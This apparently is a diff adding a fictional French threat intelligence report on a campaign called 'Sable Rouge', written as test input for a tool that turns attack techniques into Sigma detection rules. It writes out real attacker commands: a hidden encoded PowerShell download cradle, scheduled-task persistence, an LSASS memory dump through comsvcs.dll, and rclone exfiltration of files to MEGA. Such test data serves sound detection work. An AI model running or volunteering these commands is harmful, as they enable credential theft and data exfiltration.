@@ -1,0 +1,25 @@
+RAPPORT CTI FICTIF - Campagne « Sable Rouge »
+Document d'exemple rédigé pour tester TTP2Sigma. L'acteur, les victimes et les indicateurs sont inventés.
+
+Résumé
+Entre octobre et novembre, un acteur que nous suivons sous le nom de Sable Rouge a ciblé des PME du secteur logistique au Maroc et en Afrique de l'Ouest. L'objectif semble être le vol d'identifiants et l'exfiltration de documents commerciaux.
+
+Accès initial
+Les victimes ont reçu un e-mail d'hameçonnage contenant une pièce jointe Word piégée nommée Facture_Novembre.docm. À l'ouverture du document, la macro lance PowerShell : WINWORD.EXE a démarré powershell.exe avec la ligne de commande powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA.
+
+Persistance
+Pour survivre aux redémarrages, l'attaquant crée une tâche planifiée nommée MicrosoftEdgeUpdateCore avec la commande schtasks /create /sc onlogon /tn MicrosoftEdgeUpdateCore /tr C:\Users\Public\edgeupd.exe /rl highest.
+
+Découverte
+Une fois sur le poste, les opérateurs exécutent whoami /all puis nltest /domain_trusts /all_trusts pour cartographier les relations d'approbation du domaine.
+
+Accès aux identifiants
+La mémoire du processus LSASS est extraite avec la commande rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 624 C:\Users\Public\lsass.dmp full.
+
+Exfiltration
+Les documents collectés sont envoyés vers un stockage cloud MEGA avec rclone.exe copy C:\Users\Public\data mega:backup --transfers 8. Un canal de secours en HTTPS vers le serveur de commande est également observé (T1071.001).
+
+Indicateurs (fictifs)
+- C2 : 203.0.113.45 (plage de documentation RFC 5737)
+- SHA-256 de edgeupd.exe : 9f2c1d7e4b8a6f3e5d0c9b8a7f6e5d4c3b2a1f0e9d8c7b6a5f4e3d2c1b0a9f8e
+- Domaine : update-edge-cdn[.]example
